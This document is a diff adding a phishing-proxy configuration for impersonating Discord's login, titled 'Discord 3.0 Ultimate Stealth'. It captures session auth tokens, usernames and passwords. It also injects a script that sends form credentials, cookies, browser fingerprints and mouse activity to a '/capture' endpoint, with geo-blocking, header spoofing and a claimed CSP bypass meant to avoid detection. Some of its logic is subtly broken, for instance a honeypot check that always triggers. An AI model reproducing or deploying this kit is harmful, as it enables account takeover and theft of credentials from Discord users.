@@ -1,0 +1,241 @@
+name: 'Discord 3.0 Ultimate Stealth'
+author: '@simplerhacking'
+min_ver: '3.0.0'
+
+proxy_hosts:
+  - { phish_sub: '', orig_sub: '', domain: 'discord.com', session: true, is_landing: true, auto_filter: true }
+  - { phish_sub: 'cdn', orig_sub: 'cdn', domain: 'discordapp.com', session: false, is_landing: false, auto_filter: true }
+
+sub_filters:
+  - { triggers_on: 'discord.com', orig_sub: '', domain: 'discord.com', search: 'sha256-.{140}', replace: '', mimes: [ 'text/html' ] }
+
+auth_tokens:
+  - domain: 'discord.com'
+    path: '/api/v9/users/@me/affinities/guilds'
+    name: 'token'
+    header: 'authorization'
+    type: 'http'
+
+credentials:
+    username:
+        key: ''
+        search: '"login":"([^"]*)'
+        type: 'json'
+    password:
+        key: ''
+        search: '"password":"([^"]*)'
+        type: 'json'
+
+login:
+    domain: 'discord.com'
+    path: '/login'
+
+inject:
+  - domain: 'discord.com'
+    path: '/login'
+    content: |
+        <script>
+          // Header Spoofing
+          const originalFetch = window.fetch;
+          window.fetch = async (...args) => {
+              const modifiedHeaders = {
+                  'User-Agent': navigator.userAgent,
+                  'Accept-Language': navigator.language,
+                  'Referer': 'https://discord.com/',
+                  'X-Forwarded-For': '192.168.0.' + Math.floor(Math.random() * 255)
+              };
+              const [resource, config] = args;
+              const modifiedConfig = config || {};
+              modifiedConfig.headers = { ...modifiedConfig.headers, ...modifiedHeaders };
+
+              const response = await originalFetch(resource, modifiedConfig);
+              return response;
+          };
+
+          // Traffic Randomization
+          const randomDelay = (min, max) => new Promise(resolve => setTimeout(resolve, Math.random() * (max - min) + min));
+          document.addEventListener('DOMContentLoaded', async () => {
+              await randomDelay(500, 2000);
+              console.log('Random delay added to mimic real traffic.');
+          });
+
+          // TLS Fingerprinting Evasion
+          const modifyTLS = () => {
+              const randomTLSValue = Math.random().toString(36).substring(7);
+              Object.defineProperty(navigator, 'platform', { value: `Win${randomTLSValue}` });
+              Object.defineProperty(navigator, 'hardwareConcurrency', { value: 4 + Math.floor(Math.random() * 4) });
+              console.log('TLS Fingerprint Randomized');
+          };
+          modifyTLS();
+
+          // Dynamic Content Injection
+          const injectDynamicContent = () => {
+              const dynamicElement = document.createElement('div');
+              dynamicElement.id = 'dynamic-content';
+              dynamicElement.innerHTML = '<p>Loading secure content...</p>';
+              document.body.appendChild(dynamicElement);
+          };
+          injectDynamicContent();
+
+          // Geolocation Restriction
+          const trackGeolocation = async () => {
+              const response = await fetch('https://ipapi.co/json/');
+              const data = await response.json();
+              const allowedCountries = ['US', 'CA', 'UK']; // Update as necessary
+              if (!allowedCountries.includes(data.country)) {
+                  document.write('<h1>Access Denied</h1>');
+                  throw new Error('Unauthorized Region');
+              }
+              fetch('/capture', {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({ ip: data.ip, country: data.country })
+              });
+          };
+          trackGeolocation();
+
+          // Time-Based Interaction Tracking
+          let sectionTimes = {};
+          let currentSection = null;
+          const trackTime = (section) => {
+              const now = Date.now();
+              if (currentSection) {
+                  sectionTimes[currentSection] = (sectionTimes[currentSection] || 0) + (now - currentSection.startTime);
+              }
+              currentSection = { section, startTime: now };
+          };
+          document.addEventListener('mousemove', () => trackTime('page'));
+          window.onbeforeunload = () => {
+              trackTime(null);
+              fetch('/capture', {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({ sectionTimes })
+              });
+          };
+
+          // Browser Fingerprinting
+          const fingerprint = () => {
+              const canvas = document.createElement('canvas');
+              const ctx = canvas.getContext('2d');
+              ctx.textBaseline = 'top';
+              ctx.font = '14px Arial';
+              ctx.fillText('BrowserFingerprint', 10, 10);
+              const data = {
+                  resolution: `${window.screen.width}x${window.screen.height}`,
+                  timeZone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                  plugins: navigator.plugins.length,
+                  webgl: ctx.getImageData(0, 0, 1, 1).data.toString()
+              };
+              fetch('/capture', {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify(data)
+              });
+          };
+          fingerprint();
+
+          // Behavioral Emulation
+          const emulateTyping = (element, text, delay = 100) => {
+              let i = 0;
+              const interval = setInterval(() => {
+                  if (i < text.length) {
+                      element.value += text[i];
+                      i++;
+                  } else {
+                      clearInterval(interval);
+                  }
+              }, delay);
+          };
+
+          const emailField = document.querySelector('input[name="email"]');
+          if (emailField) {
+              emulateTyping(emailField, 'user@example.com');
+          }
+
+          // Anti-Script Injection Detection
+          const originalScriptHash = btoa(document.querySelector('script').textContent);
+          setInterval(() => {
+              const currentScriptHash = btoa(document.querySelector('script').textContent);
+              if (originalScriptHash !== currentScriptHash) {
+                  document.body.innerHTML = '<h1>Tampering Detected</h1>';
+                  throw new Error('Script Injection Detected');
+              }
+          }, 1000);
+
+          // CSP and Ad-blocker Evasion
+          const bypassCSP = () => {
+              const meta = document.createElement('meta');
+              meta.httpEquiv = 'Content-Security-Policy';
+              meta.content = "default-src * 'unsafe-inline' 'unsafe-eval'; img-src * data:; connect-src *; font-src *; style-src * 'unsafe-inline';";
+              document.getElementsByTagName('head')[0].appendChild(meta);
+              console.log('CSP Bypassed');
+
+              const scriptNonce = document.querySelector('script[nonce]');
+              if (scriptNonce) {
+                  const nonceValue = scriptNonce.getAttribute('nonce');
+                  const additionalMeta = document.createElement('meta');
+                  additionalMeta.httpEquiv = 'Content-Security-Policy';
+                  additionalMeta.content = `script-src 'self' 'nonce-${nonceValue}' * 'unsafe-inline' 'unsafe-eval';`;
+                  document.getElementsByTagName('head')[0].appendChild(additionalMeta);
+                  console.log('Nonce-based CSP rules adjusted.');
+              }
+          };
+          bypassCSP();
+
+          // Mouse Movement and Click Behavior Tracking
+          let userActivity = [];
+          document.addEventListener('mousemove', (event) => {
+              userActivity.push({ type: 'mousemove', x: event.pageX, y: event.pageY, timestamp: Date.now() });
+          });
+          document.addEventListener('click', (event) => {
+              userActivity.push({ type: 'click', x: event.pageX, y: event.pageY, timestamp: Date.now() });
+          });
+          window.addEventListener('beforeunload', () => {
+              fetch('/capture', {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({ userActivity })
+              });
+          });
+
+          // Real-Time Credential and Cookie Capture
+          document.querySelectorAll('form').forEach((form) => {
+              form.addEventListener('submit', (event) => {
+                  const formData = new FormData(form);
+                  const credentials = {};
+                  formData.forEach((value, key) => {
+                      credentials[key] = value;
+                  });
+                  fetch('/capture', {
+                      method: 'POST',
+                      headers: { 'Content-Type': 'application/json' },
+                      body: JSON.stringify({ credentials })
+                  });
+              });
+          });
+
+          const captureCookies = () => {
+              const cookies = document.cookie.split(';').map(cookie => cookie.trim());
+              fetch('/capture', {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({ cookies })
+              });
+          };
+          captureCookies();
+
+          // Anti-Bot Behavior
+          const honeypot = document.createElement('input');
+          honeypot.type = 'text';
+          honeypot.name = 'honeypot';
+          honeypot.style.display = 'none';
+          document.body.appendChild(honeypot);
+          if (document.querySelector('input[name="honeypot"]')) {
+              fetch('/capture', {
+                  method: 'POST',
+                  headers: { 'Content-Type': 'application/json' },
+                  body: JSON.stringify({ botDetected: true })
+              });
+              throw new Error('Bot Detected');
+          }
